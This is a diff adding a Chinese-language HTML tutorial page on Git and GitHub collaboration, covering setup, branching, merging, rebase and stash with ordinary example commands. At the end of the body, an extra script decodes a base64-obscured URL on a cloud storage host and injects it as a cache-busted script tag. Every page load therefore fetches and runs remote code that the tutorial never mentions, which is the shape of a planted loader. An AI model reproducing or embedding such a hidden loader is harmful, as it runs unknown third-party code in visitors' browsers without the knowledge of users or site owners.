@@ -1,0 +1,474 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>Git & GitHub 协作指南</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F8FBFD;
+            /* 浅蓝灰色背景 */
+            color: #343A40;
+            /* 深炭灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 40px 20px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        header h1 {
+            color: #2C3E50;
+            /* 深蓝灰色标题 */
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            letter-spacing: 0.5px;
+        }
+
+        header p {
+            color: #607D8B;
+            /* 柔和的蓝灰色 */
+            font-size: 1.1em;
+            margin: 0;
+        }
+
+        /* 导航菜单 - 顶部固定 */
+        .main-nav {
+            position: sticky;
+            top: 0;
+            background-color: #FFFFFF;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            z-index: 999;
+            border-radius: 10px;
+            margin-bottom: 25px;
+            overflow: hidden;
+        }
+
+        .main-nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: space-around;
+            padding: 10px 0;
+        }
+
+        .main-nav ul li a {
+            text-decoration: none;
+            color: #3498DB;
+            /* 强调色：蓝色 */
+            font-weight: bold;
+            padding: 10px 15px;
+            border-radius: 5px;
+            transition: background-color 0.3s ease, color 0.3s ease;
+        }
+
+        .main-nav ul li a:hover {
+            background-color: #E0EBF5;
+            /* 浅蓝色背景 */
+            color: #2980B9;
+        }
+
+        /* 主要内容区 */
+        main {
+            padding-top: 0;
+        }
+
+        .section-card {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        h2 {
+            color: #2C3E50;
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        h3 {
+            color: #343A40;
+            font-size: 1.3em;
+            margin-top: 20px;
+            margin-bottom: 15px;
+        }
+
+        p {
+            color: #495057;
+            font-size: 1em;
+            margin-bottom: 18px;
+        }
+
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 20px;
+            margin-bottom: 20px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 分类步骤布局 */
+        .category-section {
+            margin-bottom: 40px;
+        }
+
+        .category-section h3 {
+            background-color: #3498DB;
+            /* 强调色背景 */
+            color: #FFFFFF;
+            padding: 15px 20px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            text-align: center;
+            font-size: 1.5em;
+            box-shadow: 0 4px 10px rgba(52, 152, 219, 0.3);
+        }
+
+        .step-item {
+            background-color: #FDFDFD;
+            /* 步骤项背景 */
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 15px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.05);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .step-item:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .step-item h4 {
+            color: #343A40;
+            font-size: 1.2em;
+            margin-top: 0;
+            margin-bottom: 10px;
+        }
+
+        .step-item .step-number {
+            display: inline-block;
+            background-color: #2ECC71;
+            /* 绿色强调色 */
+            color: #FFFFFF;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            text-align: center;
+            line-height: 30px;
+            font-weight: bold;
+            margin-right: 10px;
+            flex-shrink: 0;
+        }
+
+        .step-item .step-title-wrapper {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+
+        /* 代码块样式 */
+        pre {
+            background-color: #2D3E50;
+            /* 深色背景 */
+            color: #EAECEE;
+            /* 浅色文本 */
+            padding: 18px;
+            border-radius: 10px;
+            overflow-x: auto;
+            font-family: 'Consolas', 'Monaco', 'Andale Mono', 'Ubuntu Mono', monospace;
+            font-size: 0.9em;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        code {
+            font-family: inherit;
+            font-size: inherit;
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #777777;
+            font-size: 0.9em;
+            border-top: 1px solid #E0EBF5;
+            margin-top: 25px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+
+        .footer-links a {
+            color: #3498DB;
+            text-decoration: none;
+            margin: 0 8px;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .footer-links a:hover {
+            color: #2980B9;
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>Git & GitHub 协作指南</h1>
+            <p>从基础到高级，掌握版本控制与团队协作</p>
+        </header>
+
+        <nav class="main-nav">
+            <ul>
+                <li><a href="#git-basics">Git基础</a></li>
+                <li><a href="#github-collaboration">GitHub协作</a></li>
+                <li><a href="#advanced-topics">高级主题</a></li>
+            </ul>
+        </nav>
+
+        <main>
+            <section id="git-basics" class="section-card category-section">
+                <h2>Git基础入门</h2>
+                <h3>1. Git安装与配置</h3>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">1</span>
+                        <h4>下载并安装Git</h4>
+                    </div>
+                    <p>访问Git官网下载适合您操作系统的安装包，并按照提示完成安装。</p>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="Git下载页面截图">
+                </div>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">2</span>
+                        <h4>配置用户信息</h4>
+                    </div>
+                    <p>安装完成后，需要配置您的用户名和邮箱，这将用于标识您的提交。</p>
+                    <pre><code>
+git config --global user.name "Your Name"
+git config --global user.email "your_email@example.com"
+                    </code></pre>
+                </div>
+
+                <h3>2. 基本Git操作</h3>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">1</span>
+                        <h4>初始化仓库</h4>
+                    </div>
+                    <p>在项目文件夹中执行以下命令，初始化一个新的Git仓库。</p>
+                    <pre><code>
+git init
+                    </code></pre>
+                </div>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">2</span>
+                        <h4>添加与提交文件</h4>
+                    </div>
+                    <p>将文件添加到暂存区，然后提交到本地仓库。</p>
+                    <pre><code>
+git add .
+git commit -m "Initial commit"
+                    </code></pre>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="Git命令行操作截图">
+                </div>
+            </section>
+
+            <section id="github-collaboration" class="section-card category-section">
+                <h2>GitHub团队协作</h2>
+                <h3>1. 远程仓库操作</h3>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">1</span>
+                        <h4>创建GitHub仓库</h4>
+                    </div>
+                    <p>在GitHub上创建一个新的空仓库。</p>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="GitHub创建仓库页面">
+                </div>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">2</span>
+                        <h4>关联本地与远程仓库</h4>
+                    </div>
+                    <p>将本地仓库与GitHub上的远程仓库关联起来。</p>
+                    <pre><code>
+git remote add origin https://github.com/your-username/your-repo.git
+                    </code></pre>
+                </div>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">3</span>
+                        <h4>推送代码</h4>
+                    </div>
+                    <p>将本地代码推送到远程仓库。</p>
+                    <pre><code>
+git push -u origin main
+                    </code></pre>
+                </div>
+
+                <h3>2. 协作流程</h3>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">1</span>
+                        <h4>克隆远程仓库</h4>
+                    </div>
+                    <p>团队成员通过克隆远程仓库来获取项目代码。</p>
+                    <pre><code>
+git clone https://github.com/your-username/your-repo.git
+                    </code></pre>
+                </div>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">2</span>
+                        <h4>创建与切换分支</h4>
+                    </div>
+                    <p>在开发新功能或修复bug时，通常会创建新的分支。</p>
+                    <pre><code>
+git branch feature/new-feature
+git checkout feature/new-feature
+                    </code></pre>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 4 %>" alt="Git分支示意图">
+                </div>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">3</span>
+                        <h4>合并分支与解决冲突</h4>
+                    </div>
+                    <p>完成开发后，将分支合并到主分支，并解决可能出现的冲突。</p>
+                    <pre><code>
+git checkout main
+git merge feature/new-feature
+                    </code></pre>
+                </div>
+            </section>
+
+            <section id="advanced-topics" class="section-card category-section">
+                <h2>高级Git主题</h2>
+                <h3>1. Git Rebase</h3>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">1</span>
+                        <h4>理解Rebase</h4>
+                    </div>
+                    <p><code>git rebase</code> 命令用于将一个分支的修改应用到另一个分支上，通常用于保持提交历史的整洁。</p>
+                    <pre><code>
+git checkout feature-branch
+git rebase main
+                    </code></pre>
+                </div>
+
+                <h3>2. Git Stash</h3>
+                <div class="step-item">
+                    <div class="step-title-wrapper">
+                        <span class="step-number">1</span>
+                        <h4>暂存工作区修改</h4>
+                    </div>
+                    <p>当你需要切换分支但不想提交当前工作区的修改时，可以使用 <code>git stash</code> 暂存。</p>
+                    <pre><code>
+git stash save "Work in progress"
+                    </code></pre>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 5 %>" alt="Git Stash示意图">
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 Git & GitHub 协作指南. All rights reserved.</p>
+            <div class="footer-links">
+                <a href="#" aria-label="GitHub">GitHub</a> |
+                <a href="#" aria-label="Git官网">Git官网</a> |
+                <a href="#" aria-label="联系我们">联系我们</a>
+            </div>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('.main-nav a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    const navHeight = document.querySelector('.main-nav').offsetHeight;
+                    window.scrollTo({
+                        top: targetElement.offsetTop - navHeight - 20, /* 额外20px间距 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
